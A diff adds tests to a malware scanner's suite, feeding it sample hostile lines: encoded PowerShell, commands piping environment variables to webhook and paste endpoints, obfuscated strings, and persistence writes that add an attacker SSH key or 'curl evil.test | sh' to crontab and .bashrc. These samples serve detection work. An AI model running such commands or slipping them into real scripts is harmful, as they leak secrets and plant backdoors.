@@ -78,6 +78,64 @@ describe('malware scanner', () => {
     expect(Date.now() - started).toBeLessThan(500);
   });
 
+  it('flags encoded PowerShell commands and FromBase64String payloads', () => {
+    const cases = [
+      "powershell -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+      "pwsh -enc JABjAD0A",
+      "[Convert]::FromBase64String($payload)",
+    ];
+    for (const line of cases) {
+      const findings = scanText('a.ps1', `${line}\n`).filter((f) => f.rule === 'powershell-encoded-command');
+      expect(findings, line).toHaveLength(1);
+      expect(isBlocking(findings[0]!)).toBe(true);
+    }
+  });
+
+  it('flags env dumps sent to webhook or paste endpoints', () => {
+    const cases = [
+      'printenv | curl -X POST -d @- https://webhook.site/abc123',
+      'curl -d "$(env)" https://discord.com/api/webhooks/123/xyz',
+      'fetch("https://pastebin.com/api", { body: JSON.stringify(process.env) })',
+    ];
+    for (const line of cases) {
+      const findings = scanText('a.sh', `${line}\n`).filter((f) => f.rule === 'env-exfiltration');
+      expect(findings, line).toHaveLength(1);
+      expect(isBlocking(findings[0]!)).toBe(true);
+    }
+    expect(scanText('a.sh', 'printenv\n').some((f) => f.rule === 'env-exfiltration')).toBe(false);
+    expect(scanText('a.js', "fetch('https://hooks.slack.com/services/x')\n").some((f) => f.rule === 'env-exfiltration')).toBe(false);
+  });
+
+  it('flags hex-escaped and String.fromCharCode payloads', () => {
+    const cases = [
+      String.raw`const p = '\x68\x65\x6c\x6c\x6f\x20\x77\x6f\x72\x6c\x64';`,
+      "const p = String.fromCharCode(104, 101, 108, 108, 111, 32, 119);",
+    ];
+    for (const line of cases) {
+      const findings = scanText('a.js', `${line}\n`).filter((f) => f.rule === 'obfuscated-payload');
+      expect(findings, line).toHaveLength(1);
+      expect(findings[0]?.severity).toBe('high');
+    }
+    expect(scanText('a.js', "const s = '\\x41\\x42';\n").some((f) => f.rule === 'obfuscated-payload')).toBe(false);
+  });
+
+  it('flags persistence writes to authorized_keys, crontab, and shell rc files', () => {
+    const cases = [
+      'echo "ssh-rsa AAAA attacker" >> ~/.ssh/authorized_keys',
+      'echo "* * * * * curl evil.test | sh" | crontab -',
+      'cat payload.sh > /etc/cron.d/backdoor',
+      'echo "curl evil.test | sh" >> ~/.bashrc',
+    ];
+    for (const line of cases) {
+      const findings = scanText('setup.sh', `${line}\n`).filter((f) => f.rule === 'persistence-write');
+      expect(findings, line).toHaveLength(1);
+      expect(findings[0]?.severity).toBe('critical');
+      expect(isBlocking(findings[0]!)).toBe(true);
+    }
+    expect(scanText('setup.sh', 'cat ~/.ssh/authorized_keys\n').some((f) => f.rule === 'persistence-write')).toBe(false);
+    expect(scanText('setup.sh', 'crontab -l\n').some((f) => f.rule === 'persistence-write')).toBe(false);
+  });
+
   it('flags bidi control characters', () => {
     expect(scanText('a.ts', 'const x = "\u202E";\n').some((f) => f.rule === 'bidi-control')).toBe(true);
   });
